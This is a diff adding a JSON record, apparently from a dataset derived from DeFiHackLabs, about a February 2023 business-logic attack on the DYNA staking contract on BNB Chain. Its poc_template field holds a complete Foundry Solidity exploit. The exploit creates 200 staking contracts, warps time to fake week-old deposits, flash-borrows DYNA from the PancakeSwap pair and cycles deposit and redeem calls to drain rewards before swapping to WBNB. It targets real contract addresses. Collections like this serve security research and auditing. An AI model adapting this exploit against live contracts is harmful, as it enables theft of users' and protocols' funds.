@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20230222_dyna",
+  "slug": "dyna_businesslogicfl",
+  "vuln_type": "Business Logic Flaw",
+  "protocol_name": "- DYNA",
+  "attack_date": "2023-02-22",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "- DYNA - Business Logic Flaw - Lost: ~$21k - Lost: ~$21k",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @Analysis\n// https://twitter.com/BlockSecTeam/status/1628319536117153794\n// https://twitter.com/BeosinAlert/status/1628301635834486784\n// @TX\n// https://bscscan.com/tx/0x06bbe093d9b84783b8ca92abab5eb8590cb2321285660f9b2a529d665d3f18e4\n// https://bscscan.com/tx/0xc09678fec49c643a30fc8e4dec36d0507dae7e9123c270e1f073d335deab6cf0\n\ninterface IStakingDYNA {\n    function deposit(\n        uint256 _stakeAmount\n    ) external;\n    function redeem(\n        uint256 _redeemAmount\n    ) external;\n}\n\ninterface IDYNA is IERC20 {\n    function _setMaxSoldAmount(\n        uint256 maxvalue\n    ) external;\n    function _maxSoldAmount() external view returns (uint256);\n}\n\ncontract StakingReward {\n    IERC20 DYNA = IERC20(0x5c0d0111ffc638802c9EfCcF55934D5C63aB3f79);\n    IStakingDYNA StakingDYNA = IStakingDYNA(0xa7B5eabC3Ee82c585f5F4ccC26b81c3Bd62Ff3a9);\n    address Owner;\n\n    constructor(\n        address owner\n    ) {\n        Owner = owner;\n        DYNA.approve(address(StakingDYNA), type(uint256).max);\n    }\n\n    function deposit(\n        uint256 amount\n    ) external {\n        StakingDYNA.deposit(amount);\n    }\n\n    function withdraw(\n        uint256 amount\n    ) external {\n        StakingDYNA.redeem(amount);\n        DYNA.transfer(Owner, DYNA.balanceOf(address(this)));\n    }\n}\n\ncontract ContractTest is Test {\n    IDYNA DYNA = IDYNA(0x5c0d0111ffc638802c9EfCcF55934D5C63aB3f79);\n    IERC20 WBNB = IERC20(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c);\n    IStakingDYNA StakingDYNA = IStakingDYNA(0xa7B5eabC3Ee82c585f5F4ccC26b81c3Bd62Ff3a9);\n    Uni_Router_V2 Router = Uni_Router_V2(0x10ED43C718714eb63d5aA57B78B54704E256024E);\n    Uni_Pair_V2 Pair = Uni_Pair_V2(0xb6148c6fA6Ebdd6e22eF5150c5C3ceE78b24a3a0);\n    StakingReward stakingReward;\n    StakingReward[] StakingRewardList;\n    uint256 flashLoanAmount;\n    address DYNAOwner = 0xA8Ff6C807654c5B2B55f188e9a7Ce31C8d192353;\n\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"bsc\", 25_879_486);\n        cheats.label(address(DYNA), \"DYNA\");\n        cheats.label(address(WBNB), \"WBNB\");\n        cheats.label(address(Router), \"Router\");\n        cheats.label(address(Pair), \"Pair\");\n        cheats.label(address(StakingDYNA), \"StakingDYNA\");\n    }\n\n    function testExploit() external {\n        StakingRewardFactory();\n        DYNA.transfer(address(Pair), 1); //\n        DYNA.transfer(tx.origin, 1e17);\n        //\n        cheats.startPrank(tx.origin);\n        // Bypass Sold Amount Limit\n        DYNA.transfer(address(Pair), 1); //\n        cheats.stopPrank();\n        //\n        cheats.warp(block.timestamp + 7 * 24 * 60 * 60);\n        // deposit a week ago\n        flashLoanAmount = DYNA.balanceOf(address(Pair)) - 3;\n        Pair.swap(flashLoanAmount, 0, address(this), new bytes(1));\n        DYNAToWBNB();\n\n        emit log_named_decimal_uint(\"Attacker WBNB balance after exploit\", WBNB.balanceOf(address(this)), 18);\n    }\n\n    function StakingRewardFactory() internal {\n        deal(address(DYNA), address(this), 1001 * 1e18);\n        uint256 preStakingRewardAmount = 1000 * 1e18 / 200;\n        for (uint256 i; i < 200; ++i) {\n            stakingReward = new StakingReward(address(this));\n            DYNA.transfer(address(stakingReward), preStakingRewardAmount);\n            stakingReward.deposit(preStakingRewardAmount);\n            StakingRewardList.push(stakingReward);\n        }\n    }\n\n    function pancakeCall(address sender, uint256 amount0, uint256 amount1, bytes calldata data) external {\n        uint256 listLength = StakingRewardList.length;\n        for (uint256 i; i < listLength; ++i) {\n            uint256 amount = DYNA.balanceOf(address(this));\n            DYNA.transfer(address(StakingRewardList[i]), amount);\n            StakingRewardList[i].deposit(amount);\n            StakingRewardList[i].withdraw(amount);\n        }\n        DYNA.transfer(address(Pair), flashLoanAmount * 100_000 / 9975 / 9 + 1000);\n    }\n\n    function DYNAToWBNB() internal {\n        DYNA.transfer(tx.origin, DYNA.balanceOf(address(this)));\n        cheats.startPrank(tx.origin);\n        DYNA.approve(address(Router), type(uint256).max);\n        address[] memory path = new address[](2);\n        path[0] = address(DYNA);\n        path[1] = address(WBNB);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            DYNA.balanceOf(tx.origin), 0, path, address(this), block.timestamp\n        );\n        cheats.stopPrank();\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2023-02/DYNA_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~$21k"
+  }
+}
